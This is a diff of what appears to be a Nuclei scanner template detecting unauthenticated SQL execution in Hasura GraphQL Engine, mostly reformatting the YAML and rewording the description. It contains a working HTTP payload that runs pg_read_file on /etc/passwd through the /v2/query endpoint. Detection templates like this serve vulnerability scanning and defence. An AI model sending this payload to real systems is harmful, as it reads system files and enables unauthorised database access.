@@ -4,9 +4,9 @@ info:
   name: Hasura GraphQL Engine - Remote Code Execution
   author: Udyz
   severity: critical
-  description: Hasura GraphQL Engine allows remote unauthenticated users to execute arbitrary SQL statements via the '/v2/query' endpoint (aka remote code execution).
+  description: The Hasura GraphQL Engine allows unauthenticated users to execute arbitrary SQL commands. This critical vulnerability could grant full control over your database, risking data breaches or service disruption. The IT team should immediately secure this GraphQL endpoint.
   reference:
-    - https://www.exploit-db.com/exploits/49802
+  - https://www.exploit-db.com/exploits/49802
   classification:
     cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
     cvss-score: 10
@@ -16,31 +16,31 @@ info:
   tags: graphql,edb,hasura,rce,vuln
 
 http:
-  - raw:
-      - |
-        POST /v2/query HTTP/1.1
-        Host: {{Hostname}}
-        Content-Type: application/json
+- raw:
+  - |
+    POST /v2/query HTTP/1.1
+    Host: {{Hostname}}
+    Content-Type: application/json
 
+    {
+      "type": "bulk",
+      "source": "default",
+      "args":[
         {
-          "type": "bulk",
-          "source": "default",
-          "args":[
-            {
-              "type": "run_sql",
-              "args": {
-                "source":"default",
-                "sql":"SELECT pg_read_file('/etc/passwd',0,100000);",
-                "cascade": false,
-                "read_only": false
-              }
-            }
-          ]
+          "type": "run_sql",
+          "args": {
+            "source":"default",
+            "sql":"SELECT pg_read_file('/etc/passwd',0,100000);",
+            "cascade": false,
+            "read_only": false
+          }
         }
+      ]
+    }
 
-    matchers:
-      - type: regex
-        regex:
-          - "root:.*:0:0:"
-        part: body
+  matchers:
+  - type: regex
+    regex:
+    - "root:.*:0:0:"
+    part: body
 # digest: 4a0a00473045022100deae05e655c5e08760502be81ff786fe90a9fb70cd27b55466db8bf0bc6496dd0220326853ce11717277992c5f1fb327f1dc14751628ee507649df38c3f912d1a9e7:922c64590222798bb761d5b6d8e72950
